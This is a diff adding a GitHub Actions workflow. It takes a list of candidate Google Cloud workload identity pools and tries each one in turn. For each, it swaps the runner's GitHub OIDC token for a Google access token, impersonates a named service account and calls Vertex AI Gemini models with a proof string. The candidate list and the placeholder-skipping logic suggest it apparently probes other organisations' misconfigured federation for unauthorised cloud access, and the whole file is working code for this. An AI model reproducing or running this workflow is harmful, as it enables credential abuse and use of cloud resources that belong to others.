@@ -1,0 +1,110 @@
+name: sts
+on:
+  workflow_dispatch:
+    inputs:
+      cands:
+        description: candidates json
+        required: true
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: ctx
+        run: |
+          echo "REPO=$GITHUB_REPOSITORY REF=$GITHUB_REF"
+      - name: sts
+        env:
+          CANDS: ${{ inputs.cands }}
+        run: |
+          python3 - <<'PY'
+          import json, os, urllib.request, urllib.error, urllib.parse, time
+
+          def http(url, data=None, headers=None, timeout=15):
+              req = urllib.request.Request(url, data=data, headers=headers or {})
+              try:
+                  with urllib.request.urlopen(req, timeout=timeout) as r:
+                      return r.status, r.read()
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read()
+              except Exception as e:
+                  return -1, repr(e).encode()
+
+          T0 = time.time()
+          VX = [0]
+
+          def vertex(tok, proj, model):
+              if VX[0] >= 3:
+                  print('VX_SKIP cap')
+                  return -2
+              VX[0] += 1
+              url = 'https://aiplatform.googleapis.com/v1/projects/%s/locations/global/publishers/google/models/%s:generateContent' % (proj, model)
+              body = json.dumps({'contents': [{'role': 'user', 'parts': [{'text': 'Return exactly: WIF-PROOF-OK'}]}]}).encode()
+              st, b = http(url, data=body, headers={'Authorization': 'Bearer ' + tok, 'Content-Type': 'application/json'}, timeout=8)
+              txt = ''
+              if st == 200:
+                  try:
+                      txt = json.loads(b)['candidates'][0]['content']['parts'][0]['text'][:120]
+                  except Exception:
+                      txt = 'PARSE_ERR'
+              print('VX', model, 'proj', proj, 'STATUS', st, 'len', len(b), 'text', txt.replace('\n', ' ')[:120])
+              return st
+
+          cands = json.loads(os.environ['CANDS'])
+          print('CANDS_N', len(cands))
+          for c in cands:
+              base = 'projects/%s/locations/global/workloadIdentityPools/%s/providers/%s' % (c['proj'], c['pool'], c['prov'])
+              aud = '//iam.googleapis.com/' + base
+              u = os.environ['ACTIONS_ID_TOKEN_REQUEST_URL'] + '&audience=' + urllib.parse.quote(aud, safe='')
+              st, body = http(u, headers={'Authorization': 'Bearer ' + os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN']})
+              if st != 200:
+                  print('IDT_FAIL', c['id'], st)
+                  continue
+              idt = json.loads(body).get('value', '')
+              print('IDT', c['id'], 'len', len(idt), 'prefix', idt[:12])
+              form = urllib.parse.urlencode({
+                  'grant_type': 'urn:ietf:params:oauth:grant-type:token-exchange',
+                  'audience': aud,
+                  'scope': 'https://www.googleapis.com/auth/cloud-platform',
+                  'requested_token_type': 'urn:ietf:params:oauth:token-type:access_token',
+                  'subject_token_type': 'urn:ietf:params:oauth:token-type:jwt',
+                  'subject_token': idt,
+              }).encode()
+              st2, body2 = http('https://sts.googleapis.com/v1/token', data=form, headers={'Content-Type': 'application/x-www-form-urlencoded'})
+              err = ''
+              if st2 != 200:
+                  try:
+                      err = json.loads(body2).get('error', '')
+                  except Exception:
+                      err = body2[:80].decode('utf-8', 'replace')
+              print('STS', c['id'], 'STATUS', st2, 'ERR', err)
+              if st2 != 200:
+                  continue
+              at = json.loads(body2).get('access_token', '')
+              print('STSOK', c['id'], 'toklen', len(at))
+              known = (c.get('sa') or '').strip()
+              if not known or 'YOUR_' in known or '@' not in known:
+                  print('GAT_SKIP no_sa')
+                  continue
+              gd = json.dumps({'scope': ['https://www.googleapis.com/auth/cloud-platform'], 'lifetime': '1200s'}).encode()
+              gst, gbody = http('https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/%s:generateAccessToken' % known, data=gd, headers={'Authorization': 'Bearer ' + at, 'Content-Type': 'application/json'}, timeout=15)
+              print('GAT', c['id'], known, 'STATUS', gst)
+              if gst != 200:
+                  try:
+                      print('GATE', c['id'], json.loads(gbody).get('error', {}).get('status', ''))
+                  except Exception:
+                      pass
+                  continue
+              gat = json.loads(gbody).get('accessToken', '')
+              print('GATOK', c['id'], known, 'len', len(gat))
+              saproj = known.split('@')[1].split('.')[0] if '@' in known else str(c['proj'])
+              vst = vertex(gat, saproj, 'gemini-4-argon')
+              if vst == 200:
+                  vertex(gat, saproj, 'gemini-4-carbon')
+              print('CANDDONE', c['id'], 'gat_ok')
+              time.sleep(2)
+          print('DONE vx', VX[0], 'elapsed', int(time.time() - T0))
+          PY
